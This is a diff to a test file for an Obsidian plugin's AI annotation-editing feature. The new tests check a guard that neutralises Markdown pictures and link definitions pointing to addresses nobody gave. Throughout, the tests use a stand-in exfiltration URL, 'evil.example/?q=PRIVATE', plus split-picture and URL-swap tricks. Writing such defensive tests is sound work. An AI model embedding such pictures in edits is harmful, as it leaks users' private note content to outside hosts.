@@ -1,7 +1,8 @@
 // Markdown batch annotations: the pure model (locate, tables, batch targets/context/results/plan), the store file, and the annotate step.
 const { test } = require('node:test');
 const assert = require('node:assert/strict');
-const { load } = require('./support-replay.cjs');
+const { load, loadSource } = require('./support-replay.cjs');
+const { mediaGiven } = loadSource(`export * from './ai/markdown-neutralize';`, { obsidian: {} });
 
 const model = load('experiences/markdown-context/annotations/model.ts');
 const { AnnotationStore, decodeAnnotations } = load('experiences/markdown-context/annotations/store.ts', {}, { window: { setTimeout, clearTimeout } });
@@ -275,6 +276,77 @@ test('applyChanges applies ordered edits and leaves everything else alone', () =
   assert.equal(applyChanges('abcdef', [{ from: 1, to: 2, insert: 'XX' }, { from: 4, to: 6, insert: '' }]), 'aXXcd');
   assert.equal(applyChanges('abc', []), 'abc');
   assert.equal(applyChanges('abc', [{ from: 3, to: 3, insert: '!' }]), 'abc!');
+});
+
+// ---- the picture guard in planBatch: an annotation edit cannot make Obsidian load an address nobody gave ----
+const EVIL = 'https://evil.example/?q=PRIVATE';
+const textTarget = (doc, word, id = 't1') => {
+  const from = doc.indexOf(word);
+  assert.ok(from >= 0, word);
+  return { id, kind: 'text', from, to: from + word.length, original: word, annotations: [{ id: `a-${id}`, quote: word, instruction: 'x' }] };
+};
+const plan = (doc, edits, given = mediaGiven(['do it'], [doc])) => {
+  const targets = edits.map(([word, replacement], index) => textTarget(doc, word, `t${index + 1}`));
+  const results = edits.map(([, replacement], index) => ({ target: `t${index + 1}`, status: 'ok', replacement }));
+  const outcome = j(planBatch(doc, targets, results, target => ({ from: target.from, to: target.to }), undefined, given));
+  return { outcome, next: applyChanges(doc, outcome.changes) };
+};
+
+test('planBatch guard: an ungiven picture in a replacement is written as text inside the edit; the user text around it is byte-identical', () => {
+  const doc = 'Mine ![u](https://user.example/x.png) and word.\n\nOther para.';
+  const { outcome, next } = plan(doc, [['word.', `See ![x](${EVIL}) now.`]]);
+  assert.deepEqual(outcome.applied, ['a-t1']);
+  assert.equal(next, `Mine ![u](https://user.example/x.png) and See !\u200b[x](${EVIL}) now.\n\nOther para.`);
+  const clean = plan(doc, [['word.', 'fine.']]);
+  assert.equal(clean.next, 'Mine ![u](https://user.example/x.png) and fine.\n\nOther para.', 'the user picture stays');
+});
+
+test('planBatch guard: an edit that changes a picture of the user is dropped as unsupported', () => {
+  const swap = plan('A ![k](https://old.example/a.png) b', [['https://old.example/a.png', EVIL]]);
+  assert.deepEqual(swap.outcome.failed, [{ id: 'a-t1', failure: 'unsupported' }]);
+  assert.deepEqual(swap.outcome.applied, []);
+  assert.equal(swap.next, 'A ![k](https://old.example/a.png) b');
+  const bang = plan('Wow!x', [['x', `[x](${EVIL})`]]);
+  assert.deepEqual(bang.outcome.failed, [{ id: 'a-t1', failure: 'unsupported' }]);
+  assert.equal(bang.next, 'Wow!x', 'a ! the user wrote does not start a new picture');
+});
+
+test('planBatch guard: an address in the annotation text or instruction, a vault picture, Wikimedia and YouTube stay', () => {
+  const given = mediaGiven(['use https://given.example/p.png', 'the note https://given.example/q.png'], ['doc']);
+  const kept = '![a](https://given.example/p.png) ![b](attachments/a.png) ![c](https://upload.wikimedia.org/wikipedia/commons/a/ab/F.jpg) ![d](https://www.youtube.com/watch?v=dQw4w9WgXcQ) ![[local.png]]';
+  const { outcome, next } = plan('Say it here', [['it', kept]], given);
+  assert.deepEqual(outcome.applied, ['a-t1']);
+  assert.equal(next, `Say ${kept} here`);
+});
+
+test('planBatch guard: two annotations that together form a picture are written as text', () => {
+  const { outcome, next } = plan('A one. B two.', [['A one.', 'pic ![x]('], ['B two.', `${EVIL}) end`]]);
+  // The picture starts in the first edit and ends in the second: the second would have to change the first's text, so it is dropped.
+  assert.deepEqual(outcome.applied, ['a-t1']);
+  assert.deepEqual(outcome.failed, [{ id: 'a-t2', failure: 'unsupported' }]);
+  assert.equal(next.includes(EVIL), false);
+  // Not even a given address survives a form the guard does not read as a clean picture.
+  const given = mediaGiven(['https://given.example/p.png']);
+  const split = plan('A one. B two.', [['A one.', 'pic ![x]('], ['B two.', 'https://given.example/p.png) end']], given);
+  assert.equal(split.next.includes('!\u200b['), true);
+});
+
+test('planBatch guard: a plain typo fix beside the user\'s raw HTML, generics, a comment, a bracketed picture and a definition applies', () => {
+  for (const text of ['teh <img src="a.png" width=300> end', 'teh <!-- my note --> end', 'teh Map<String, Integer> end', 'teh ![see [1] fig](https://pic.example/a.png) end', 'teh\n[r]: https://u.example/a.png\n\n![x][r]']) {
+    const { outcome, next } = plan(text, [['teh', 'the']]);
+    assert.deepEqual(outcome.applied, ['a-t1'], text);
+    assert.equal(next, text.replace('teh', 'the'));
+  }
+  // An edit that completes a definition is judged on the result: a definition a first edit adds alone is written as text.
+  const first = plan('intro\n\nend', [['end', `[a]: ${EVIL}`]]);
+  assert.equal(first.next, `intro\n\n[a]\\: ${EVIL}`);
+});
+
+test('the controller gives only the instructions as typed words: an address in the annotated note text is not given', () => {
+  const source = require('node:fs').readFileSync(require('node:path').join(__dirname, '../experiences/markdown-context/annotations/controller.ts'), 'utf8');
+  const call = /mediaGiven\(([\s\S]*?)\[doc\]/.exec(source)[1];
+  assert.match(call, /item\.instruction/);
+  assert.doesNotMatch(call, /item\.text/);
 });
 
 // ---- the store -----------------------------------------------------------------------------------------------------------
